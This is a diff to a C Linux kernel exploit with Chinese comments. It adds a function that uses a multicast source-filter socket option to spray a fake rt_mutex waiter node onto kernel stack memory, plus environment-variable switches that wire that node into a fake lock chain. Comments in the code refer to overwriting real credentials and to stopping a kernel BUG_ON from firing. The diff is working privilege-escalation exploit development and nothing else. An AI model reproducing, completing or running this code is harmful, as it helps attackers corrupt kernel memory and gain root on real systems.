@@ -1575,6 +1575,31 @@ static void ps_spray(uint64_t fill, long nfds) {
     free(fs);
 }
 
+static void xmc_spray(uint64_t X, uint64_t lk)   /* ★A432: 用 MCAST 264B 先把假节点 X 喷到 waiter-0x50 */
+{
+    unsigned char b[264];
+    struct ip_mreq mr;
+    int s = socket(AF_INET, SOCK_DGRAM, 0);
+    if (s < 0) return;
+    memset(&mr, 0, sizeof mr);
+    mr.imr_multiaddr.s_addr = htonl(0xef000001UL);
+    mr.imr_interface.s_addr = htonl(0x7f000001UL);
+    (void)setsockopt(s, IPPROTO_IP, IP_ADD_MEMBERSHIP, &mr, sizeof mr);
+    memset(b, 0, sizeof b);
+    *(uint16_t *)(b + 0x08) = AF_INET;                 /* gsr_group family */
+    *(uint16_t *)(b + 0x88) = AF_INET;                 /* gsr_source family（随后被 pselect 覆盖） */
+    *(uint64_t *)(b + 0x30 + 0x00) = 0;                /* X.tree.pc */
+    *(uint64_t *)(b + 0x30 + 0x08) = 0;                /* X.rb_right */
+    *(uint64_t *)(b + 0x30 + 0x10) = 0;                /* X.rb_left */
+    *(uint64_t *)(b + 0x30 + 0x30) = (uint64_t)g_task; /* X.task */
+    *(uint64_t *)(b + 0x30 + 0x38) = lk;               /* X.lock = mirror */
+    *(uint32_t *)(b + 0x30 + 0x40) = 200;              /* X.prio > waiter 110 */
+    *(uint64_t *)(b + 0x30 + 0x48) = 0;                /* X.deadline */
+    (void)setsockopt(s, IPPROTO_IP, 46 /*MCAST_MSFILTER*/, b, sizeof b);
+    close(s);
+    (void)X;
+}
+
 static void stamp_waiter(void)
 {
     if (getenv("G12_SKIP_STAMP")) return;   /* ★A375 */
@@ -1775,6 +1800,8 @@ static void stamp_waiter(void)
          *   且 [9] owner==0 ⇒ 干净退出 */
         uint64_t lk = getenv("G12_FX1_LK_OFF") ? bits + (uint64_t)strtoull(getenv("G12_FX1_LK_OFF"), NULL, 0)
                                                : bits + 0xc0;
+        if (getenv("G12_FX1_XMC"))   /* ★A432: 组合载体 —— MCAST 先写假节点 X（waiter-0x50），pselect 随后覆盖 family */
+            xmc_spray((uint64_t)g_stack_base + 0x3ce0ULL - 0x50ULL, lk);
         uint64_t target = 0;
         int k;
         if (getenv("G12_FX1_CREDREL"))   /* ★A407: 直接打 real cred（活指针派生，无需符号） */
@@ -1808,7 +1835,8 @@ static void stamp_waiter(void)
          *   X = bits+0x80 落在 res_in 区；X->lock = *(X+0x38) = *(bits+0xb8) = res_out[0x18] = fs[0x40] = lk ✓
          *   ⇒ rt_mutex_top_waiter(假锁) 恒返回 X 且 X->lock == 假锁 ⇒ BUG_ON 永不触发 */
         *(uint64_t *)(fs + 0x68) = getenv("G12_FX1_L0") ? 0
-                                  : (getenv("G12_FX1_X") ? (bits + 0x80) : waiter);
+                                  : (getenv("G12_FX1_XMC") ? ((uint64_t)g_stack_base + 0x3ce0ULL - 0x50ULL)
+                                  : (getenv("G12_FX1_X") ? (bits + 0x80) : waiter));
         /* ★A307: owner 若为 0，链在 [8]/[9] 就返回（很多轮因此没走到 erase）；
          * 设成 &init_task（pi_blocked_on==0）⇒ 走完 [10]-[12] 后 next_lock==NULL 干净退出 */
         *(uint64_t *)(fs + 0x70) = getenv("G12_FX1_OWNER_REL")
